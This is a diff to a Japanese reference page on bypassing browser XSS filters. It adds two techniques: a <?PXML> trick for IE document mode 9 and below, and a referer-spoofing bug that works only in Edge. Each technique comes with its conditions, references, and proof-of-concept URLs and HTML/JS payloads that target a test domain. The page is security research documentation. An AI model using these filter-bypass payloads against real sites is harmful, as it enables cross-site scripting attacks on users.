@@ -51,11 +51,13 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
     - [Adobe Acrobat Readerプラグインの利用(IEのみ)](#adobe-acrobat-readerプラグインの利用ieのみ)
     - [XMLへのContent Sniffingの利用(IEのみ)](#xmlへのcontent-sniffingの利用ieのみ)
     - [UTF-7 BOMの利用(IEのみ)](#utf-7-bomの利用ieのみ)
+    - [&lt;?PXML&gt;の利用](#pxmlの利用)
     - [リファラの利用](#リファラの利用)
       - [同じドメイン(サブドメインも含む)内にあるリンク機能の利用](#同じドメインサブドメインも含む内にあるリンク機能の利用)
       - [任意のURLを指定できる箇所でのバイパス](#任意のurlを指定できる箇所でのバイパス)
       - [脆弱なformへの送信前の状態をページ上に維持できる場合](#脆弱なformへの送信前の状態をページ上に維持できる場合)
       - [optionタグの利用](#optionタグの利用)
+      - [リファラ偽装バグの利用(Edgeのみ)](#リファラ偽装バグの利用edgeのみ)
     - [formactionの利用(情報の取得のみ)](#formactionの利用情報の取得のみ)
     - [styleでの文字参照化した文字列の利用(styleの記述のみ)](#styleでの文字参照化した文字列の利用styleの記述のみ)
   - [過去のバイパス](#過去のバイパス-1)
@@ -776,6 +778,22 @@ function go(){
 <button onclick=go()>go</button>
 ```
 
+### `<?PXML>`の利用
+攻撃可能条件:
+1. 反射型のXSSがある
+2. 注入点までに3つ以上の`<`がでてこない
+3. そのページのドキュメントモードが9以下に設定されているか、フレームに埋め込むなどで9以下のドキュメントモードを設定できる
+
+参考URL:
+* http://masatokinugawa.l0.cm/2017/05/xss13.html
+
+PoC:
+
+https://vulnerabledoma.in/bypass/text?q=%3C?PXML%3E%3Chtml:script%3Ealert(1)%3C/html:script%3E&xuac=9
+```html
+<?PXML><html:script>alert(1)</html:script>
+```
+
 ### リファラの利用
 
 IE/EdgeのXSSフィルターは、同じドメイン(サブドメインを含む)またはlocalhostからのRefererヘッダがついているケースで、XSSフィルターを動作させない。そうしたリファラを付けることができた場合バイパスが可能となる。
@@ -840,6 +858,30 @@ https://vulnerabledoma.in/bypass/form3?q=%3Cbutton%20formaction=form3%3ECLICK%3C
 <form action=submit>
 <button formaction=form3>CLICK<select name=q><option>&lt;script>alert(1)&lt;/script>
 </form>
+```
+
+#### リファラ偽装バグの利用(Edgeのみ)
+攻撃可能条件: 
+1. 反射型のXSSがある
+
+参考URL:
+* https://www.brokenbrowser.com/referer-spoofing-patch-bypass/
+
+PoC:
+
+https://l0.cm/bypass/edge_referer_spoofing.html
+```html
+<script>
+//Found by @magicmac2000
+function go(){
+  var win = window.open("edge_referer_spoofing_redirector");
+  var ifr = win.document.createElement("iframe");
+  win.document.appendChild(ifr);
+  win[0].opener = win;
+  win[0].setTimeout("alert('wait');opener.location='https://vulnerabledoma.in/bypass/text?q=<script>alert(1)<\/script>'");
+}
+</script>
+<button onclick=go()>go</button>
 ```
 
 ### formactionの利用(情報の取得のみ)
